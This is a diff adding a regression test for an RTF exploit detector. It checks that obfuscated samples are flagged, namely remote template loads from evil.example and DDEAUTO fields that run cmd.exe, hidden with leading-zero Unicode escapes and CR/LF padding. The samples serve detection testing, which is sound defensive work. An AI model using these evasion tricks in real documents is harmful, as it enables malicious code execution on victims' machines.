@@ -470,3 +470,30 @@ def test_rtf_review_r3_split_fldinst_keyword_truncation():
     f_hl = inspect_rtf_exploits(long_hl)
     assert f_hl.external_field is False
     assert f_hl.inspect_truncated is False
+
+
+def test_rtf_review_r4_leading_zeros_and_crlf_before_u_replacement():
+    """Goldfish review r4 regressions: leading-zero \\uN/\\ucN/\\binN and CR/LF before \\uN replacement."""
+    # Major 1: leading zeros in \uN and \ucN must not trigger length-cap bypass
+    lz_tpl = (
+        b"{\\rtf1{\\*\\template "
+        b"\\u000000104?\\u000000116?\\u000000116?\\u000000112?://evil.example/a.dotm}}"
+    )
+    lz_uc = b"{\\rtf1{\\field{\\*\\fldinst \\uc00000\\u68\\u68EAUTO cmd.exe}}}"
+    assert inspect_rtf_exploits(lz_tpl).remote_template is True
+    assert inspect_rtf_exploits(lz_uc).external_field is True
+
+    # Sister spot: leading-zero benign \bin000000000005 must NOT falsely flag inspect_truncated
+    lz_bin = b"{\\rtf1\\ansi{\\pict\\bin000000000005 12345}Hello}"
+    f_bin = inspect_rtf_exploits(lz_bin)
+    assert f_bin.inspect_truncated is False
+    assert f_bin.trailing_payload is False
+
+    # Major 2: raw CR/LF between \uN and its ANSI replacement '?' must be ignored per MS-RTF
+    crlf_u_fld = b"{\\rtf1{\\field{\\*\\fldinst \\u68 \r\n?\\u68 \r\n?EAUTO cmd.exe}}}"
+    crlf_u_tpl = (
+        b"{\\rtf1{\\*\\template "
+        b"\\u104 \r\n?\\u116 \r\n?\\u116 \r\n?\\u112 \r\n?://evil.example/a.dotm}}"
+    )
+    assert inspect_rtf_exploits(crlf_u_fld).external_field is True
+    assert inspect_rtf_exploits(crlf_u_tpl).remote_template is True
